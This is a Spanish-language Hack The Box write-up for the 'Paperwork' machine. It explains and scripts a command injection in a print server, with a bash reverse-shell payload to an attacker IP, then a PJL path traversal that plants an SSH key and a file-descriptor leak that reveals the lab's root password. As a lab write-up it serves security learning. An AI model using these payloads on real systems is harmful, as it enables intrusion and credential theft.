@@ -1,0 +1,448 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Paperwork - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Paperwork, una máquina easy de Hack The Box con Upload, Privilege Escalation.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Paperwork</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-09-07">7 de septiembre de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>17 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Upload</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/paperwork/paperwork.png"
+              alt="Paperwork"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/01.png" alt="22/tcp  open ssh OpensSH 10.0p2 Ubuntu Subuntus.4 (Ubuntu Linux; protocol 2.0" width="1013" height="407" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/02.png" alt="(Ubuntu), IP10.129.103.157, TitleIntranet  Document Archiving Service, nginx1.28.0" width="1775" height="155" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/03.png" alt="Maintenance Advisory: Backend spooler - ARCHIVE-01 management console is currently offline" width="1587" height="998" loading="lazy" decoding="async"></figure>
+          <p>Nos permite descargar un archivo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/04.png" alt="paperwork-archive-v1.02.zip: Zip archive data, made by v3.@ UNIX, extract using at least v" width="1607" height="372" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/05.png" alt="self.server. setsockopt (socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)" width="751" height="351" loading="lazy" decoding="async"></figure>
+          <p>Parece ser el código del servidor que corre por el puerto 1515</p>
+          <p>Vamos a revisar</p>
+          <pre data-language="python"><code>import socket
+import threading
+import subprocess
+import subprocess
+
+VALID_QUEUE = os.environ.get("LPD_QUEUE")
+
+class LpdHandler(threading.Thread):
+
+    def __init__(self, sock, addr):
+        super().__init__()
+        self.sock = sock
+        self.addr = addr
+        self.id = f"[lpd-{addr[1]}]"
+
+    def run(self):
+        try:
+            data = self.sock.recv(1024)
+            if not data: return
+            
+            command = data[0]
+            
+            if command == 2:
+                self.handle_print_job(data)
+            elif command in (3, 4):
+                self.sock.send(b"Archive_Printer is ready and printing.\n")
+                
+        except Exception as e:
+            print(f"{self.id} Error: {e}")
+        finally:
+            self.sock.close()
+
+    def handle_print_job(self, data):
+        queue = data[1:].decode().strip()
+        
+        if queue not in VALID_QUEUE:
+            print(f"{self.id} Rejected: Invalid queue '{queue}'")
+            self.sock.send(b'\x01') 
+            return
+        print(f"{self.id} Accepted job for queue: {queue}")
+        while True:
+            chunk = self.sock.recv(1024)
+            if not chunk: break
+            
+            subcommand = chunk[0]
+            self.sock.send(b'\x00') 
+                parts = chunk[1:].decode(errors='ignore').split()
+                if not parts: continue
+                
+                size = int(parts[0])
+                content = b""
+                while len(content) &lt; size:
+                    content += self.sock.recv(size - len(content) + 1)
+                
+                decoded_content = content.decode(errors='ignore')
+                
+                job_name = "Unknown"
+                for line in decoded_content.split('\n'):
+                    line = line.strip()
+                    if line.startswith('J'):
+                        job_name = line[1:]
+                        break
+                
+                print(f"{self.id} Executing archive for: {job_name}")
+                subprocess.Popen(f"echo 'Archive: {job_name}' &gt;&gt; /tmp/archive.log", shell=True)
+                
+                self.sock.send(b'\x00') 
+                self.sock.send(b'\x00')
+                while self.sock.recv(4096):
+                    pass
+                break
+
+class LpdServer:
+
+    def __init__(self, ip='0.0.0.0', port=1515):
+        self.server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        self.server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        self.server.bind((ip, port))
+        self.server.listen(100)
+        print(f"[*] LPD Server listening on {port}")
+
+    def run(self):
+        while True:
+            sock, addr = self.server.accept()
+            LpdHandler(sock, addr).start()
+
+if __name__ == "__main__":
+    LpdServer(port=1515).run()</code></pre>
+          <p>Vamos a correrlo localmente para analizar cómo podemos explotarlo</p>
+          <p>Ok, para poder comunicarnos con el servidor debemos entender como mandar los datos</p>
+          <p>En este caso, en el código podemos ver lo siguiente</p>
+          <pre data-language=""><code>command = data[0]
+            
+            if command == 2:
+                self.handle_print_job(data)
+            elif command in (3, 4):
+                self.sock.send(b"Archive_Printer is ready and printing.\n")</code></pre>
+          <p>El servidor como dato espera un 2,3 o 4</p>
+          <p>Entonces, si corremos el servidor y mandamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/06.png" alt=" echo -e \@x2'  nc 127.0.0.1 1515" width="517" height="610" loading="lazy" decoding="async"></figure>
+          <p>En el servidor necesitamos exportar es variable con cualquier valor</p>
+          <p>Y miremos que cuando es dos responde a esa manera, luego vamos en profundo con esa función a la que llama</p>
+          <p>Pero si mandamo un 3 o 4 responde con la otra parte del condicional</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/07.png" alt="A &amp; /home/n30x/Academy/HTB/Machines/content" width="581" height="201" loading="lazy" decoding="async"></figure>
+          <p>Entonces,</p>
+          <p>OJO</p>
+          <p>Usamos echo -e porque el servidor recibe binario en raw, eso lo sabemos por esta parte del script</p>
+          <pre data-language=""><code>queue = data[1:].decode().strip()</code></pre>
+          <p>Entonces, sin echo -e se enviaría como string literal y no como hex</p>
+          <p>Entonces, vamos a analizar la función</p>
+          <p>Bueno, es en esta parte donde tenemos el command injection</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/08.png" alt="subprocess.Popen(f*echo 'Archive: {job_name}'  /tmp/archive.log”, shell=True)" width="783" height="87" loading="lazy" decoding="async"></figure>
+          <p>Debemos encontrar una forma en la que job_name valga lo que nos interese</p>
+          <p>Pero antes de llegar a esto necesitamos saber el valor de la variable LPD_QUEUE para poder saltar este if</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/09.png" alt="print(f{self.id} Rejected: Invalid queue '{queue}')" width="511" height="86" loading="lazy" decoding="async"></figure>
+          <p>Entonces, viendo en la web</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/10.png" alt="Maintenance Advisory: Backend spooler - ARCHIVE-01 management console is currently offline" width="955" height="606" loading="lazy" decoding="async"></figure>
+          <p>archivo_intake debe ser</p>
+          <p>Ahora, entonces, sabiendo que la vulnerabilidad está en job_name</p>
+          <p>Ok</p>
+          <p>Veamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/11.png" alt="for line in decoded_content.split('\n'):" width="710" height="221" loading="lazy" decoding="async"></figure>
+          <p>job_name sale de decoded_content y verifica que haya una J en una de las lineas de las que divide con el split(\n) en decoded_content y luego toma lo que sigue después de esa J</p>
+          <p>Osea, espera algo así -&gt; Jcontenido</p>
+          <p>Osea, si tenemos algo así</p>
+          <pre data-language=""><code>"H hostname\nP usuario\nJ'; whoami; echo '\n"</code></pre>
+          <p>Sí nos funcionaría porque la J está en el comienzo de la línea</p>
+          <p>Pero y ahora, ese decoded_content de dónde sale</p>
+          <p>De esta parte</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/12.png" alt="parts = chunk1:.decode(error:" width="558" height="326" loading="lazy" decoding="async"></figure>
+          <p>Osea, luego de que sí mandemos el valor correcto del queue, se entra a esa parte, en la que debemos mandar el tamaño de lo que vamos a mandar</p>
+          <p>Entones, en estar parte, chunk valdría lo que el sevidor espera que le enviemos</p>
+          <p>Y qué es lo que espera?</p>
+          <p>Bueno, si vemos esta parte</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/13.png" alt="parts = chunk1:.decode(errors='ignore').split()" width="611" height="238" loading="lazy" decoding="async"></figure>
+          <p>Ok, crea una variable parts que toma de chunk desde la posición 1 hasta al final y lo guarda en ua lista separando por espacios (split())</p>
+          <p>Entonces, luego, toma la primera posición de parts para tomarlo como el size del contenido que vamos a enviar después</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/14.png" alt="content += self.sock.recv(size - len(content) + 1)" width="735" height="217" loading="lazy" decoding="async"></figure>
+          <p>Y es aquí cuando nosotros ya enviamos nuestro decoded_content teniendo J y el comando que queramos inyectar</p>
+          <p>Entonces, en el segundo envío debemos enviar el tamaño exacto de nuestro payload</p>
+          <p>Pero recordemos que como parts toma desde la posición 1, en la posición 0 debemos poner yo creo que 2 porque como es el comando que pusimos al inicio, pongamos el dos</p>
+          <p>Y esto nos lleva al siguiente script</p>
+          <pre data-language="python"><code>import socket
+import time
+
+TARGET = "10.129.103.157"
+PORT = 1515
+QUEUE = "archive_intake" 
+
+payload_cmd = "bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.14.133/443 0&gt;&amp;1'"
+job_line = f"J'; {payload_cmd}; echo '"
+content = (job_line + "\n").encode()
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((TARGET, PORT))
+
+# 1. Comando 2 + queue
+s.send(bytes([2]) + QUEUE.encode() + b"\n")
+time.sleep(0.3)   # Este time lo dejamos para que las respuestas no se envíen todo de una
+
+# 2. número cualquiera + tamaño del payload + cualquier cosa
+header = f"{len(content)} cuaquierCosa\n".encode()
+s.send(bytes([2]) + header)
+time.sleep(0.3)   
+
+# 3. Enviamos el payload
+s.send(content)
+
+resp = s.recv(4096)
+print("Respuesta:", resp)
+
+s.close()</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/15.png" alt="bash: cannot set terminal process group (987): Inappropriate ioctl for device" width="848" height="288" loading="lazy" decoding="async"></figure>
+          <p>Tenemos la shell</p>
+          <p>Que la máquina se llame paperwork me hace pensar en copyfail</p>
+          <p>OK</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/16.png" alt="Toot 1505 ©.0 0.0 14936 2320 ? Ss 21:25 ©:00 nginx: master process /usr/sbin/nginx -g daem" width="1070" height="63" loading="lazy" decoding="async"></figure>
+          <p>Esto es way too suspicious</p>
+          <p>Vamos a analizarlo localmente</p>
+          <p>Ok, para explotar eso necesitamos ser archivist</p>
+          <p>Vamos a buscar maneras de escalar privilegios a archivist</p>
+          <p>SI vemos los puertos abiertos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/17.png" alt="LISTEN" width="1652" height="72" loading="lazy" decoding="async"></figure>
+          <p>Ese 9100 vamos a buscar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/18.png" alt="archivi+ 984 0.0 0.4 28040 17564 ? Ss  21:25 ©:00 /usr/bin/python3 /home/archivist/printer" width="1732" height="37" loading="lazy" decoding="async"></figure>
+          <p>Nos dice algo de jetdirect</p>
+          <p>Vamos a buscar de esto en internet</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/19.png" alt="The primary raw TCP port used for HP Jetdirect network printing is Bort9100. &amp; 4 +1" width="750" height="260" loading="lazy" decoding="async"></figure>
+          <p>Busquemos por CVEs</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/20.png" alt="An HP Jetdirect path traversal vulnerability involves attackers using directory traversal" width="681" height="401" loading="lazy" decoding="async"></figure>
+          <p>Hay un Path Trasversal</p>
+          <p>Entoncs, podemos inyectar unas credenciales en authorized_keys del usuario archivist</p>
+          <p>Vamos a generarnos unas claves ssh</p>
+          <p>Como este usuario no tiene directorio lo debemos crear como un archivo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/21.png" alt="Enter passphrase for *./llave (empty for no passphrase):" width="773" height="541" loading="lazy" decoding="async"></figure>
+          <p>Ahora, para poder explotar esto podemos usar este script del python</p>
+          <pre data-language=""><code>import socket, time
+
+key = b'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO0JpaMXH9/itNLgtPUJjIjWEVjZ7hR6uhcUwm9yHQik lp@paperwork\n'
+
+s = socket.socket()
+s.connect(('127.0.0.1', 9100))
+s.sendall(b'\x1b%-12345X@PJL\r\n')
+time.sleep(1)
+
+s.sendall(f'@PJL FSDOWNLOAD NAME="../.ssh/authorized_keys" SIZE={len(key)}\r\n'.encode())
+time.sleep(1)
+s.recv(4096)
+
+s.sendall(key)
+time.sleep(1)
+s.recv(4096)
+s.close()</code></pre>
+          <p>Veamos si podemos escribirlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/22.png" alt="exploit.py linpeas_host_checker_1833.err 1llave systemd-private-4bade4dc13ee4096a7e9762938" width="1597" height="318" loading="lazy" decoding="async"></figure>
+          <p>Ok</p>
+          <p>Intentemos conectarnos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/23.png" alt="ED25519 key fingerprint is SHA256:tzMbEYKv6k7bNzmaghpok1CXAX3BBYDWOTJmWSGAYdo ." width="902" height="397" loading="lazy" decoding="async"></figure>
+          <p>Pudimos conectarnos</p>
+          <p>Ahora, como este usuario podemos enumerar más cosas</p>
+          <p>Entonces, ahora sí, volviendo al script del daemon</p>
+          <pre data-language="python"><code>#!/usr/bin/python3
+import socket, os, array, hashlib
+import zipfile
+import shutil
+
+try:
+    admin_fd = os.open("/etc/paperwork/admin_pins.conf", os.O_RDONLY)
+except Exception:
+    os._exit(1)
+
+LOG_PATH = "/home/archivist/printer/logs/commands.log"
+
+def get_admin_secret():
+    data = os.pread(admin_fd, 1024, 0).decode().strip()
+    if "ADMIN_PASSWORD=" in data:
+        return data.split("ADMIN_PASSWORD=")[1].split("\n")[0]
+    return data
+
+def scan_for_malice():
+    if not os.path.exists(LOG_PATH):
+        return False
+    with open(LOG_PATH, 'r') as f:
+        content = f.read().upper()
+        if any(trigger in content for trigger in ["FSQUERY", "FSUPLOAD", "FSDOWNLOAD"]):
+            return True
+    return False
+
+def trigger_lockdown(conn):
+    try:
+        log_fd = os.open(LOG_PATH, os.O_RDONLY)
+        evidence_bundle = array.array("i", [log_fd, admin_fd])
+        msg = b"ALERT: SECURITY_VIOLATION. FORENSIC_CONTEXT_ATTACHED."
+        conn.sendmsg([msg], [(socket.SOL_SOCKET, socket.SCM_RIGHTS, evidence_bundle)])
+
+        zip_path = "/root/quarantine/evidence.zip"
+        with zipfile.ZipFile(zip_path, 'w', zipfile.ZIP_DEFLATED) as zipf:
+            zipf.write(LOG_PATH, arcname="commands.log")
+
+
+        with open(LOG_PATH, 'w') as f:
+            f.truncate(0)
+
+        os.close(log_fd)
+    except:
+        pass
+
+def main():
+    socket_path = "/run/paperwork/mgmt.sock"
+    if os.path.exists(socket_path): os.remove(socket_path)
+    if not os.path.exists("/run/paperwork"): os.makedirs("/run/paperwork")
+
+    s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+    s.bind(socket_path)
+    os.chmod(socket_path, 0o660)
+    os.chown(socket_path, 0, 1000) 
+    s.listen(5)
+
+    while True:
+        conn, _ = s.accept()
+        
+        if scan_for_malice():
+            trigger_lockdown(conn)
+        else:
+            secret = get_admin_secret()
+            token = hashlib.sha256(f"SYSTEM_CLEAN:{secret}".encode()).hexdigest()
+            conn.sendall(f"STATUS: SYSTEM_CLEAN\nSIGNATURE: {token}\n".encode())
+            
+        conn.close()
+
+if __name__ == "__main__":
+    main()</code></pre>
+          <p>Entonces, esto es un servidor Unix Socket</p>
+          <p>Cuando alguien se conecta al mismo</p>
+          <p>Hay dos caminos</p>
+          <pre data-language=""><code>secret = get_admin_secret()  # lee /etc/paperwork/admin_pins.conf
+token = hashlib.sha256(f"SYSTEM_CLEAN:{secret}".encode()).hexdigest()
+conn.sendall(f"STATUS: SYSTEM_CLEAN\nSIGNATURE: {token}\n".encode())</code></pre>
+          <p>Manda un token firmado con la contrseña secreta del admin</p>
+          <p>Pero si se triggea el lockdown, que ocurre cuando una de esas palabras están en el archivo del log /home/archivist/printer/logs/commands.log</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/24.png" alt="if any(trigger in content for trigger in FSQUERY, FSUPLOAD, FSDOWNLOAD):" width="860" height="181" loading="lazy" decoding="async"></figure>
+          <p>El camino que toma es el siguiente</p>
+          <pre data-language=""><code>log_fd = os.open(LOG_PATH, os.O_RDONLY)
+evidence_bundle = array.array("i", [log_fd, admin_fd])
+conn.sendmsg([msg], [(socket.SOL_SOCKET, socket.SCM_RIGHTS, evidence_bundle)])</code></pre>
+          <p>Entonces, es aquí cuando ocurre la vulnerabilidad</p>
+          <p>Dónde? Pues, en esta parte</p>
+          <pre data-language=""><code>evidence_bundle = array.array("i", [log_fd, admin_fd])
+conn.sendmsg([msg], [(socket.SOL_SOCKET, socket.SCM_RIGHTS, evidence_bundle)])</code></pre>
+          <p>Cuando un proceso abre un archivo en Linux, el sistema operativo le da un número (file descriptor) que representa "tengo este archivo abierto", y los permisos solo se verifican en ese momento de apertura. El daemon corre como root, entonces cuando arranca y hace <code>os.open("/etc/paperwork/admin_pins.conf")</code>, obtiene ese número sin problema — y lo guarda en <code>admin_fd</code> para siempre mientras el proceso vive.</p>
+          <p>Ahora, Linux tiene un mecanismo llamado <code>SCM_RIGHTS</code> que permite pasarle ese número a otro proceso a través de un Unix socket, y lo importante es que <strong>el proceso receptor puede usarlo para leer el archivo sin que el kernel vuelva a verificar permisos</strong>, porque el archivo ya estaba abierto por root. El error del daemon es que cuando triggereamos el lockdown (escribiendo "FSQUERY" en el log), en vez de mandarnos solo el fd de los logs como evidencia forense, nos manda los dos fds juntos: el del log <strong>y</strong> el del archivo de contraseñas. Nos conectamos al socket, recibimos ambos fds, y con el segundo  podemos leer <code>/etc/paperwork/admin_pins.conf</code> directamente, aunque como usuario <code>lp</code> nunca hubiéramos podido abrirlo por nuestra cuenta.</p>
+          <p>Ahora, para poder explotarlo tenemos el siguiente script</p>
+          <pre data-language="python"><code>import socket
+import array
+import os
+
+sock_path = "/run/paperwork/mgmt.sock"
+log = "/home/archivist/printer/logs/commands.log"
+
+with open(log, "a") as f:
+    f.write("FSQUERY\n")
+
+r = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+r.connect(sock_path)
+
+buf, anc, flags, addr = r.recvmsg(1024, socket.CMSG_SPACE(2 * 4))
+r.close()
+
+fds = array.array("i")
+for lvl, typ, data in anc:
+    if lvl == socket.SOL_SOCKET and typ == socket.SCM_RIGHTS:
+        fds.frombytes(data[:len(data) - len(data) % fds.itemsize])
+
+print(os.read(fds[1], 1024).decode())</code></pre>
+          <h2>El contexto</h2>
+          <p>El daemon está corriendo como root y tiene abierto <code>/etc/paperwork/admin_pins.conf</code> desde que arrancó. Nosotros somos <code>lp</code> y no podemos leer ese archivo directamente. El objetivo es conseguir que el daemon nos lo entregue sin darse cuenta.</p>
+          <h2>Triggear el lockdown</h2>
+          <pre data-language="python"><code>with open(log, "a") as f:
+    f.write("FSQUERY\n")</code></pre>
+          <p>El daemon tiene una lógica donde si <code>scan_for_malice()</code> detecta "FSQUERY" en el log, entra al camino del lockdown — que es el camino donde nos manda los file descriptors. Entonces simplemente escribimos esa palabra en el log para que cuando el daemon lo lea, decida entrar por ese camino en vez del camino normal que nos mandaría un token inútil.</p>
+          <h2>Conectarnos al socket</h2>
+          <pre data-language="python"><code>r = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+r.connect(sock_path)</code></pre>
+          <p>El daemon está escuchando en <code>/run/paperwork/mgmt.sock</code>. Cuando nos conectamos, acepta la conexión, lee el log, ve "FSQUERY", y ejecuta <code>trigger_lockdown()</code>. En ese momento nos manda el mensaje con los file descriptors por el socket.</p>
+          <h2>Recibir los file descriptors</h2>
+          <p>Acá está la parte más importante. Normalmente para leer de un socket usaríamos <code>recv()</code>, pero <code>recv()</code> solo puede recibir texto o bytes normales. Los file descriptors viajan en un canal especial llamado <strong>ancillary data</strong>, y para recibirlos necesitamos <code>recvmsg()</code>:</p>
+          <pre data-language="python"><code>buf, anc, flags, addr = r.recvmsg(1024, socket.CMSG_SPACE(2 * 4))</code></pre>
+          <p>Esto nos devuelve cuatro cosas: <code>buf</code> que es el mensaje de texto normal, <code>anc</code> que son los datos auxiliares donde vienen los file descriptors, y <code>flags</code> y <code>addr</code> que no nos importan. El <code>socket.CMSG_SPACE(2 * 4)</code> le dice cuánto espacio reservar para los datos auxiliares — son 2 file descriptors y cada uno ocupa 4 bytes porque es un número entero.</p>
+          <h2>Extraer los file descriptors del ancillary data</h2>
+          <pre data-language="python"><code>fds = array.array("i")
+for lvl, typ, data in anc:
+    if lvl == socket.SOL_SOCKET and typ == socket.SCM_RIGHTS:
+        fds.frombytes(data[:len(data) - len(data) % fds.itemsize])</code></pre>
+          <p><code>anc</code> es una lista de tuplas, cada una con nivel, tipo, y los bytes crudos. Iteramos buscando específicamente las que tengan <code>SCM_RIGHTS</code> como tipo, que son las que contienen file descriptors. <code>fds.frombytes()</code> convierte esos bytes crudos en números enteros utilizables, y el cálculo del slice es para no leer bytes incompletos al final. Después de esto <code>fds[0]</code> es el fd del log y <code>fds[1]</code> es el fd del admin config.</p>
+          <h2>Leer el archivo con el fd recibido</h2>
+          <pre data-language="python"><code>print(os.read(fds[1], 1024).decode())</code></pre>
+          <p><code>fds[1]</code> es el número que representa <code>/etc/paperwork/admin_pins.conf</code> ya abierto por root. Con <code>os.read()</code> lo leemos usando ese número directamente. El kernel no vuelve a verificar permisos porque el archivo ya fue abierto — nosotros solo usamos el ticket que el daemon nos regaló sin querer.</p>
+          <p>Y al ejecutar el exploit vamos a obtener la contraseña de admin</p>
+          <p>ApparelMortuaryCedar22</p>
+          <p>Que es la misma que la de root</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/25.png" alt="Tootepaperwork: /tmp# cat /Ioot/root.txt" width="457" height="178" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/paperwork/26.png" alt="Congratulations (@ Ne0xX best of luck in capturing flags ahead!" width="858" height="496" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
